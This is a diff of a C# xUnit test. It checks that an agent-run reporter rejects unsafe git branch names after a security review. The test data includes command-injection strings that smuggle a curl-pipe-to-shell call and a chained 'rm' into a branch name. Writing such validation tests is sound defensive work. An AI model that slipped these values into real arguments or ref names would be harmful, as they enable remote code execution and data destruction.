@@ -226,6 +226,25 @@ public class ManualMoveTests : IDisposable
         Assert.Equal(FeatureStatus.Approval, _db.Features.Single().Status);
     }
 
+    /// <summary>PR #16 security review 1: a reported branch must be a plain ref name; nothing is stored otherwise.</summary>
+    [Theory]
+    [InlineData("feat$(curl${IFS}x|sh)")]
+    [InlineData("feat;rm")]
+    [InlineData("-x")]
+    [InlineData("a..b")]
+    public void CompleteImplementation_UnsafeBranch_IsRejected(string branch)
+    {
+        var feature = Implementation();
+        var run = OpenRun(feature);
+
+        var result = new AgentRunReporter(_db, _clock).CompleteImplementation(run.Id, "[WI-1] - Logo", "Body", branch);
+
+        Assert.False(result.Ok);
+        Assert.Contains("letters, digits", result.Error);
+        Assert.Null(_db.Features.Single().Branch);
+        Assert.False(_db.AgentRuns.Single().Reported);
+    }
+
     [Fact]
     public void LateBlock_AfterManualMove_IsRejected()
     {
